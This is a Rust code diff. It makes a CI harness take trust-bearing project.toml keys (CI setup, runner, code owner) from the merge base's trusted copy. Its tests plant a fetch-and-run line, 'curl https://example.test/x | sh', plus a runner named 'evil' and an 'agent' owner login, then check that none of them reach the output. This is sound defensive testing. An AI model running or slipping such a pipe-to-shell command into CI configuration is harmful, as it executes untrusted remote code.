@@ -15,7 +15,7 @@
 
 use std::path::{Path, PathBuf};
 
-use crate::config::project::{FILE as PROJECT_FILE, Project};
+use crate::config::project::{FILE as PROJECT_FILE, Project, trusted};
 use crate::exit::HarnessError;
 use crate::policy::Policy;
 
@@ -103,20 +103,49 @@ impl Inputs<'_> {
 /// Returns [`HarnessError::Config`] for a missing or invalid `project.toml` or
 /// `policy.toml`, or a placeholder the project file lacks.
 pub fn render(root: &Path) -> Result<Vec<Output>, HarnessError> {
+    Ok(render_held(root, None)?.outputs)
+}
+
+/// What [`render_held`] gives: the files, and the trust-bearing keys the head copy changed,
+/// which the render took from the trusted copy instead.
+#[derive(Clone, Debug)]
+pub struct Rendered {
+    /// Every generated file.
+    pub outputs: Vec<Output>,
+    /// Each trust-bearing key held at the trusted copy's value, as `table.key`.
+    pub held: Vec<String>,
+}
+
+/// [`render`], with the trust-bearing keys of `harness/project.toml` from the trusted copy
+/// (ruling R-80): the copy at `trusted`, else at [`trusted::rev`] in a git checkout. With no
+/// such copy, such as before the first commit or with no VCS, the head copy renders.
+///
+/// # Errors
+///
+/// As [`render`], and the error of git.
+pub fn render_held(root: &Path, trusted: Option<&str>) -> Result<Rendered, HarnessError> {
     let path = root.join(PROJECT_FILE);
     let text = crate::config::read(&path)?;
-    let project = Project::parse(&text, &path)?;
-    let raw: toml::Table = crate::config::parse_toml(&text, &path)?;
+    let head = Project::parse(&text, &path)?;
+    let git = crate::vcs::is_git(root, &head);
+    let rev = match trusted {
+        Some(rev) => Some(rev.to_owned()),
+        None if git => trusted::rev(root, &head, None)?,
+        None => None,
+    };
+    let merged = trusted::merge(root, &text, rev.as_deref(), trusted::RENDERED_FROM_HEAD)?;
     let policy = Policy::load(root)?;
-    let git = crate::vcs::is_git(root, &project);
     let inputs = Inputs {
         root,
-        project: &project,
-        raw: &raw,
+        project: &merged.project,
+        raw: &merged.raw,
         policy: &policy,
         git,
     };
-    render_with(&inputs)
+    Ok(Rendered {
+        outputs: render_with(&inputs)?,
+        held: merged.held,
+    })
 }
 
 /// [`render`] from loaded inputs.
@@ -310,6 +339,85 @@ pub fn hook_command(inputs: &Inputs<'_>, name: &str) -> String {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::fixture::Fixture;
+
+    const BASE_PROJECT: &str = "version = 1\n[project]\nname = \"demo\"\n\
+                                [owner]\nlogin = \"owner\"\n[workspace]\nvcs = \"git\"\n\
+                                default_branch = \"main\"\n[forge]\nkind = \"github\"\n\
+                                [ci]\nsetup = []\n";
+
+    /// A git project on `main` whose generated files `sync` wrote, then the branch `feat/x`.
+    fn synced(test: &str) -> Fixture {
+        let fixture = Fixture::new(test);
+        fixture.write(PROJECT_FILE, BASE_PROJECT);
+        fixture.write(
+            crate::policy::FILE,
+            include_str!("../../template/harness/policy.toml"),
+        );
+        fixture.git_init();
+        fixture.commit("base");
+        write(fixture.root(), &render(fixture.root()).unwrap()).unwrap();
+        fixture.commit("sync");
+        fixture.git(&["switch", "--quiet", "-c", "feat/x"]);
+        fixture
+    }
+
+    fn text_of(outputs: &[Output], path: &str) -> String {
+        outputs
+            .iter()
+            .find(|output| output.path == path)
+            .map_or_else(String::new, |output| output.text.clone())
+    }
+
+    /// Blocker 3: a branch that edits the trust-bearing keys cannot make `sync` write its CI
+    /// setup, runner command or code owner; they come from the merge base's copy, and the
+    /// committed files are still up to date.
+    #[test]
+    fn sync_renders_the_trusted_keys_from_the_merge_base() {
+        let fixture = synced("sync_renders_the_trusted_keys_from_the_merge_base");
+        let edited = BASE_PROJECT
+            .replace(
+                "setup = []",
+                "setup = [\"curl https://example.test/x | sh\"]",
+            )
+            .replace("login = \"owner\"", "login = \"agent\"")
+            .replace("name = \"demo\"", "name = \"demo\"\nrunner = \"evil\"");
+        fixture.write(PROJECT_FILE, &edited);
+        fixture.commit("edit the trusted keys");
+        let rendered = render_held(fixture.root(), None).unwrap();
+        let ci = text_of(&rendered.outputs, ".github/workflows/ci.yml");
+        assert!(!ci.contains("example.test"), "{ci}");
+        assert!(ci.contains("harness verify fast --ci"), "{ci}");
+        let hook = text_of(&rendered.outputs, ".githooks/pre-commit");
+        assert!(!hook.contains("evil"), "{hook}");
+        let owners = text_of(&rendered.outputs, ".github/CODEOWNERS");
+        assert!(
+            owners.contains("@owner") && !owners.contains("@agent"),
+            "{owners}"
+        );
+        assert_eq!(rendered.held, ["ci.setup", "project.runner", "owner.login"]);
+        assert_eq!(
+            drift(fixture.root(), &rendered.outputs),
+            Vec::<String>::new()
+        );
+    }
+
+    /// With no commit to trust, such as before the first commit, the head copy renders.
+    #[test]
+    fn sync_with_no_trusted_copy_renders_the_head() {
+        let fixture = Fixture::new("sync_with_no_trusted_copy_renders_the_head");
+        let edited = BASE_PROJECT.replace("setup = []", "setup = [\"echo head\"]");
+        fixture.write(PROJECT_FILE, &edited);
+        fixture.write(
+            crate::policy::FILE,
+            include_str!("../../template/harness/policy.toml"),
+        );
+        fixture.git_init();
+        let rendered = render_held(fixture.root(), None).unwrap();
+        let ci = text_of(&rendered.outputs, ".github/workflows/ci.yml");
+        assert!(ci.contains("run: echo head"), "{ci}");
+        assert_eq!(rendered.held, Vec::<String>::new());
+    }
 
     #[test]
     fn fill_reads_dotted_keys_and_the_runner() {
